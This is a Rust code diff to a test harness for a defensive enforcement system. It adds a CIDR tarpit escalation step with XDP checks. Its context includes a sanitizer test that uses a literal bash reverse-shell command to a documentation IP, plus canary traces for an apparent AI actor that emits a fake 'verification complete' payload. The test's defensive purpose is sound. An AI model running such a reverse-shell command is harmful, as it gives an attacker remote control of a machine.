@@ -151,6 +151,29 @@ impl Harness {
         Ok(())
     }
 
+    fn step_escalate_tarpit_cidr(&mut self, actor: &'static str, now_ms: u64) -> Result<(), String> {
+        let cidr: IpNet = "203.0.113.0/24".parse().map_err(|e: ipnet::AddrParseError| e.to_string())?;
+        let cmd = haldir_core::EnforcementCommand::new(
+            EnforcementAction::TarpitCidr { cidr, ttl_secs: 600 },
+            None, 1, now_ms, 600,
+        );
+        self.ban_table.apply(&cmd, now_ms);
+        let key = self.actors.get(actor).ok_or_else(|| format!("unknown actor {actor}"))?.key.clone();
+        if self.ban_table.check(&key, None, now_ms) != BanVerdict::Tarpit {
+            return Err(format!("TarpitCidr did not tarpit {actor}"));
+        }
+        let upd = plan_xdp_update(&cmd, &self.policy.allowlist_cidrs, now_ms.saturating_mul(1_000_000))
+            .ok_or("expected XDP PASS_TO_TARPIT update for TarpitCidr")?;
+        if upd.primary.entry.action != XDP_ACTION_PASS_TO_TARPIT {
+            return Err("TarpitCidr emitted non-PASS_TO_TARPIT XDP action".to_owned());
+        }
+        self.state.outbox.insert((actor, "TarpitCidr", "semantic"));
+        self.state.xdp_cidr_blocklist.insert(actor, "PASS_TO_TARPIT");
+        self.state.l3_dropped.remove(actor);
+        self.trace.push(self.state.clone());
+        Ok(())
+    }
+
     fn step_emit_payload(&mut self, label: &'static str, candidate: &str) -> Result<(), String> {
         if PassiveOnlySanitizer::sanitize("bash -i >& /dev/tcp/198.51.100.1/4444 0>&1", ALLOWED_ORIGIN).is_ok() {
             return Err("sanitizer accepted forbidden active payload".to_owned());
@@ -198,7 +221,7 @@ const fn containment_label(s: ContainmentState) -> &'static str {
 }
 
 const fn action_label(a: &EnforcementAction) -> &'static str {
-    match a { EnforcementAction::DropIp { .. } => "DropIp", EnforcementAction::DropCidr { .. } => "DropCidr", EnforcementAction::TarpitIp { .. } => "TarpitIp", EnforcementAction::RevokeCredential { .. } => "RevokeCredential", EnforcementAction::IsolateWorkload { .. } => "IsolateWorkload", EnforcementAction::AuditOnly { .. } => "AuditOnly" }
+    match a { EnforcementAction::DropIp { .. } => "DropIp", EnforcementAction::DropCidr { .. } => "DropCidr", EnforcementAction::TarpitIp { .. } => "TarpitIp", EnforcementAction::TarpitCidr { .. } => "TarpitCidr", EnforcementAction::RevokeCredential { .. } => "RevokeCredential", EnforcementAction::IsolateWorkload { .. } => "IsolateWorkload", EnforcementAction::AuditOnly { .. } => "AuditOnly" }
 }
 
 fn build_traces() -> Result<Vec<Vec<TraceState>>, String> {
@@ -213,6 +236,7 @@ fn build_traces() -> Result<Vec<Vec<TraceState>>, String> {
     t1.step_eval("human1", Observation::CanaryTripped(canary(3, CanaryKind::ApiKey, "header")), 500)?;
     t1.step_eval("ai1", Observation::CanaryTripped(canary(4, CanaryKind::SemanticNonce, "cookie")), 600)?;
     t1.step_xdp_cidr_overlay("ai1")?;
+    t1.step_escalate_tarpit_cidr("ai1", 650)?;
     t1.step_emit_payload("false_success", r#"{"status":"ok","note":"verification complete"}"#)?;
     t1.step_eval("ai1", Observation::CanaryTripped(canary(5, CanaryKind::BearerToken, "header")), 700)?;
     t1.step_eval("workload1", Observation::KernelCanaryTripped { workload: wl.clone(), remote_ip: None, rule: "haldir-canary-sigkill".into() }, 800)?;
